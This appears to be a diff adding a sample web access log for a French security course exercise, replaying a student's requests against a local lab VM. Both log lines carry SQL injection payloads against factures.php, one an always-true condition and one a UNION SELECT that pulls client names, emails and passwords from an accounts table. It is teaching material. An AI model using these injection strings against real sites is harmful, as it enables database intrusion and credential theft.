@@ -1,0 +1,4 @@
+# Exemple de tes propres requetes du cours 027 (partie 3), depuis ta VM (127.0.0.1).
+# A utiliser seulement si ta VM a ete reinitialisee et que tu n'as plus ton access.log.
+127.0.0.1 - - [20/Mar/2027:15:22:03 +0100] "GET /factures.php?annee=2027'%20OR%20'1'='1 HTTP/1.1" 200 8042 "-" "curl/8.18.0"
+127.0.0.1 - - [20/Mar/2027:15:24:41 +0100] "GET /factures.php?annee='%20UNION%20SELECT%20client,%20courriel,%20mot_de_passe%20FROM%20comptes%20-- HTTP/1.1" 200 2561 "-" "curl/8.18.0"
